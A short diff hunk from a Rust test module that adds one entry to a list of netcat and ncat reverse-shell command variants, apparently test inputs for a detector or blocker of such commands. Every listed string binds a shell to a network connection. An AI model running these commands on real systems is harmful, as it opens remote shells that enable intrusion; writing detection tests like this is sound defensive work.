@@ -204,6 +204,7 @@ mod tests {
             "nc -c -e /bin/sh h 80",
             "nc -lce /bin/sh",
             "nc -e/bin/bash h 80",
+            "nc -ebash h 80",
             "ncat h 80 -c 'bash -i'",
             "ncat --exec=/bin/bash h 80",
             "ncat --sh-exec 'exec sh' h 80",
